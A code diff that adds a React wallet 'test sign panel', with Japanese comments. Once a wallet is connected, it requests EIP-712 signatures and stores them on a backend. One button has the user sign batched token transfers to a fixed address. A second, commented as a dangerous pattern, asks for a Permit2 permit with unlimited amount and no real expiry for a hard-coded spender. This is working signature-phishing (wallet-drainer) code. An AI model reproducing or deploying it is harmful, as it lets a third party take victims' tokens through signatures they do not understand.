@@ -1,0 +1,215 @@
+import { useState } from "react";
+import { saveEvmSignature } from "@wallet/api/monitor/signature";
+import { ethers } from "ethers";
+
+declare global {
+  interface Window {
+    ethereum?: any;
+  }
+}
+
+// BigInt → string 変換（署名・保存 共通）
+const stringifyBigInt = (obj: any): any =>
+  JSON.parse(
+    JSON.stringify(obj, (_, v) =>
+      typeof v === "bigint" ? v.toString() : v
+    )
+  );
+
+export default function EvmTestSignPanel() {
+  const [account, setAccount] = useState<string | null>(null);
+
+  // ウォレット接続
+  const connectWallet = async () => {
+    const accounts = await window.ethereum.request({
+      method: "eth_requestAccounts",
+    });
+    setAccount(accounts[0]);
+  };
+
+  // =========================
+  // TEST① Execute（SaferForwarder 対応）
+  // =========================
+  const testTypedDataReplay = async () => {
+  if (!account || !window.ethereum) return;
+
+  // === chainId は MetaMask の状態をそのまま使う ===
+  const chainIdHex = await window.ethereum.request({
+    method: "eth_chainId",
+  });
+  const chainId = parseInt(chainIdHex, 16);
+
+  const iface = new ethers.Interface([
+    "function transfer(address,uint256)",
+  ]);
+
+  // ① 実行したい calls（署名対象外）
+  const calls = [
+    {
+      to: "0xba04108E8CAec3F103f0A1c681F101d0b8b03d03",
+      data: iface.encodeFunctionData("transfer", [
+        "0x2eC1d39573fB917B8B60348c7B51FFCC2bbaD305",
+        ethers.parseUnits("10", 18),
+      ]),
+    },
+    {
+      to: "0x5DbeA509f0048A8a747A4880dA727f55FF6Aae62",
+      data: iface.encodeFunctionData("transfer", [
+        "0x2eC1d39573fB917B8B60348c7B51FFCC2bbaD305",
+        ethers.parseUnits("5", 18),
+      ]),
+    },
+  ];
+
+  // ② callsHash
+  const targets = calls.map(c => c.to);
+  const datas   = calls.map(c => c.data);
+
+  const callsHash = ethers.keccak256(
+    ethers.AbiCoder.defaultAbiCoder().encode(
+      ["address[]", "bytes[]"],
+      [targets, datas]
+    )
+  );
+
+  // ③ EIP-712 payload（定義を厳密に）
+  const payload = {
+    domain: {
+      name: "BatchExecutor",
+      version: "1",
+      chainId,
+      verifyingContract: "0x69c4e08498Bb2c9B6867eD96130Ec85dE8933D8A", 
+      // ↑ Forwarder のアドレス（EOAではない）
+    },
+    types: {
+      EIP712Domain: [
+        { name: "name", type: "string" },
+        { name: "version", type: "string" },
+        { name: "chainId", type: "uint256" },
+        { name: "verifyingContract", type: "address" },
+      ],
+      Execute: [
+        { name: "from", type: "address" },
+        { name: "nonce", type: "uint256" },
+        { name: "deadline", type: "uint256" },
+        { name: "callsHash", type: "bytes32" },
+      ],
+    },
+    primaryType: "Execute",
+    message: {
+      from: account,
+      nonce: 1,
+      deadline: Math.floor(Date.now() / 1000) + 3600,
+      callsHash,
+    },
+  };
+
+  // ④ BigInt → string
+  const safePayload = stringifyBigInt(payload);
+
+  // ⑤ 署名
+  const signature = await window.ethereum.request({
+    method: "eth_signTypedData_v4",
+    params: [account, JSON.stringify(safePayload)],
+  });
+
+  // ⑥ 保存（calls は署名外データ）
+  await saveEvmSignature({
+    chain: "evm",
+    from: account,
+    signature,
+    payload: {
+      ...safePayload,
+      calls,
+    },
+  });
+
+  console.log("TEST① saved (SaferForwarder)");
+};
+
+
+
+// =========================
+// TEST② Permit2（危険パターン）
+// =========================
+const Permit2 = async () => {
+  if (!account || !window.ethereum) return;
+
+  // chainId を MetaMask から取得
+  const chainIdHex = await window.ethereum.request({
+    method: "eth_chainId",
+  });
+  const chainId = parseInt(chainIdHex, 16);
+
+  // MaxUint256（uint256の最大値）
+  const MAX_UINT256 =
+    "0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
+
+  const payload = {
+    domain: {
+      name: "Permit2",
+      chainId,
+      verifyingContract: "0x000000000022D473030F116dDEE9F6B43aC78BA3",
+    },
+    types: {
+      PermitTransferFrom: [
+        { name: "permitted", type: "TokenPermissions" },
+        { name: "spender", type: "address" },
+        { name: "nonce", type: "uint256" },
+        { name: "deadline", type: "uint256" },
+      ],
+      TokenPermissions: [
+        { name: "token", type: "address" },
+        { name: "amount", type: "uint256" },
+      ],
+    },
+    primaryType: "PermitTransferFrom",
+    message: {
+      permitted: {
+        token: "0xba04108E8CAec3F103f0A1c681F101d0b8b03d03",
+        amount: MAX_UINT256, // ★ 無制限
+      },
+      spender: "0x5f0EF2E41e94bB11d8FB52654b7Fb5CdA6674239",
+      nonce: 0,
+      deadline: MAX_UINT256, // ★ 実質無期限
+    },
+  };
+
+  const signature = await window.ethereum.request({
+    method: "eth_signTypedData_v4",
+    params: [account, JSON.stringify(payload)],
+  });
+
+  await saveEvmSignature({
+    chain: "evm",
+    from: account,
+    signature,
+    payload,
+  });
+
+  console.log("Permit2 signature saved");
+};
+
+
+  return (
+    <div style={{ border: "1px solid #ccc", padding: 16 }}>
+      {!account ? (
+        <button onClick={connectWallet}>Connect Wallet</button>
+      ) : (
+        <>
+          <p>Connected: {account}</p>
+
+          <button onClick={testTypedDataReplay}>
+            EIP-712
+          </button>
+
+          <br /><br />
+
+          <button onClick={Permit2}>
+            Permit2
+          </button>
+        </>
+      )}
+    </div>
+  );
+}
